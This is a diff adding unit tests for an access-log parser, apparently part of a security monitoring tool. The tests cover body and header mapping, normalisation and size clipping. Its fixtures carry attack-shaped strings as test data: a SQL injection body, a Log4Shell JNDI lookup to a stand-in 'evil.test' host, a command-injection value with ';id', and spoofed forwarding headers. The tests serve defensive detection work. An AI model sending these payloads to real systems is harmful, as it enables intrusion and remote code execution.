@@ -121,6 +121,175 @@ class TestAccessLogParser(unittest.TestCase):
             with self.assertRaises(ParseError):
                 parser.parse(bad)
 
+    def test_body_and_headers_mapping_normalisation_and_bounds(self) -> None:
+        # Generic json format with explicit body and headers field mappings.
+        cfg = AccessLogCfg(
+            name="api-gw",
+            path="/tmp/gw",
+            format="json",
+            asset="app",
+            fields={
+                "ts": "ts",
+                "src": "ip",
+                "method": "method",
+                "uri": "uri",
+                "status": "status",
+                "body": "request_body",
+                "headers": "headers",
+            },
+        )
+        parser = AccessLogParser(cfg, TrustedProxies([]))
+
+        # 1) String body (stored as-is, no percent-decoding) + dict-of-lists headers.
+        ev1 = parser.parse(json.dumps({
+            "ts": "2026-12-15T12:00:00Z",
+            "ip": "198.51.100.20",
+            "method": "POST",
+            "uri": "/api/submit",
+            "status": 200,
+            "request_body": "q=%27+or+1%3D1",
+            "headers": {
+                "User-Agent": ["curl/8.5.0", "ignored-second"],
+                "X-Forwarded-Host": ["evil.example"],
+                "X-Custom": "alpha",
+                "x-custom": "beta",  # duplicate after lowercasing -> first value wins
+                "X-Empty-List": [],
+                "X-Nested-Bad": {"k": "v"},
+            },
+        }))
+        self.assertEqual(ev1.body, "q=%27+or+1%3D1")
+        self.assertEqual(
+            ev1.headers,
+            {"user-agent": "curl/8.5.0", "x-forwarded-host": "evil.example", "x-custom": "alpha"},
+        )
+
+        # 2) Header text block with CRLF/LF, duplicate names, and colons inside values.
+        ev2 = parser.parse(json.dumps({
+            "ts": "2026-12-15T12:00:01Z",
+            "ip": "198.51.100.20",
+            "method": "POST",
+            "uri": "/api/submit",
+            "status": 200,
+            "request_body": '{"msg":"hello"}',
+            "headers": (
+                "Host: app.example.org:8443\r\n"
+                "X-Api-Version: ${jndi:ldap://evil.test/a}\r\n"
+                "X-Test: first\n"
+                "x-test: second\n"
+                "invalid line without colon\n"
+                "bad header name: ignored\n"
+            ),
+        }))
+        self.assertEqual(ev2.body, '{"msg":"hello"}')
+        self.assertEqual(
+            ev2.headers,
+            {
+                "host": "app.example.org:8443",
+                "x-api-version": "${jndi:ldap://evil.test/a}",
+                "x-test": "first",
+            },
+        )
+
+        # 3) Clipping: body > 4096 chars, header value > 1024 chars, > 64 headers.
+        many_headers = {f"X-H-{i:03d}": "v" * 2000 for i in range(80)}
+        ev3 = parser.parse(json.dumps({
+            "ts": "2026-12-15T12:00:02Z",
+            "ip": "198.51.100.20",
+            "method": "POST",
+            "uri": "/api/big",
+            "status": 200,
+            "request_body": "A" * 6000,
+            "headers": many_headers,
+        }))
+        self.assertEqual(len(ev3.body), 4096)
+        self.assertEqual(len(ev3.headers), 64)
+        self.assertTrue(all(len(v) == 1024 for v in ev3.headers.values()))
+
+        # Text-block clipping (> 64 lines and > 1024-char values).
+        many_lines = "\n".join(f"X-Line-{i:03d}: {'z' * 1500}" for i in range(80))
+        ev3b = parser.parse(json.dumps({
+            "ts": "2026-12-15T12:00:02.500Z",
+            "ip": "198.51.100.20",
+            "method": "POST",
+            "uri": "/api/big",
+            "status": 200,
+            "headers": many_lines,
+        }))
+        self.assertEqual(len(ev3b.headers), 64)
+        self.assertTrue(all(len(v) == 1024 for v in ev3b.headers.values()))
+
+        # 4) Bad header shapes and bad body shapes -> empty, never an error.
+        for bad_hdr in (123, True, ["User-Agent: curl"], "not a header block", "bad name: val", None):
+            ev_bad = parser.parse(json.dumps({
+                "ts": "2026-12-15T12:00:03Z",
+                "ip": "198.51.100.20",
+                "method": "POST",
+                "uri": "/api/bad",
+                "status": 200,
+                "request_body": ["not-a-string"],
+                "headers": bad_hdr,
+            }))
+            self.assertEqual(ev_bad.body, "")
+            self.assertEqual(ev_bad.headers, {})
+
+        # 5) Dotted keys for body and headers.
+        dotted_parser = AccessLogParser(
+            AccessLogCfg(
+                name="dotted",
+                path="/tmp/d",
+                format="json",
+                asset="app",
+                fields={
+                    "ts": "ts", "src": "ip", "uri": "req.uri",
+                    "body": "req.body", "headers": "req.headers",
+                },
+            ),
+            TrustedProxies([]),
+        )
+        ev_dot = dotted_parser.parse(json.dumps({
+            "ts": "2026-12-15T12:00:04Z",
+            "ip": "198.51.100.20",
+            "req": {"uri": "/x", "body": "a=1", "headers": {"X-Trace": "t1"}},
+        }))
+        self.assertEqual(ev_dot.body, "a=1")
+        self.assertEqual(ev_dot.headers, {"x-trace": "t1"})
+
+    def test_nginx_json_preset_body_and_headers_present_and_absent(self) -> None:
+        parser = AccessLogParser(
+            AccessLogCfg(name="nx", path="/tmp/nx", format="nginx-json", asset="app"),
+            TrustedProxies([]),
+        )
+        ev_present = parser.parse(json.dumps({
+            "time_iso8601": "2026-12-15T12:10:00Z",
+            "remote_addr": "203.0.113.10",
+            "request_method": "POST",
+            "request_uri": "/api/ping",
+            "status": 200,
+            "request_body": '{"host":"127.0.0.1;id"}',
+            "headers": {"X-Forwarded-Host": "spoof.test"},
+        }))
+        self.assertEqual(ev_present.body, '{"host":"127.0.0.1;id"}')
+        self.assertEqual(ev_present.headers, {"x-forwarded-host": "spoof.test"})
+
+        ev_absent = parser.parse(json.dumps({
+            "time_iso8601": "2026-12-15T12:10:01Z",
+            "remote_addr": "203.0.113.10",
+            "request_method": "GET",
+            "request_uri": "/health",
+            "status": 200,
+            "request_body": "-",
+        }))
+        self.assertEqual(ev_absent.body, "")
+        self.assertEqual(ev_absent.headers, {})
+
+        # Event positional construction remains compatible with default body/headers.
+        e_a = Event(1.0, "app", "1.2.3.4")
+        e_b = Event(1.0, "app", "1.2.3.4")
+        self.assertEqual(e_a.body, "")
+        self.assertEqual(e_a.headers, {})
+        e_a.headers["x-test"] = "1"
+        self.assertEqual(e_b.headers, {})
+
 
 class TestEveParser(unittest.TestCase):
     def setUp(self) -> None:
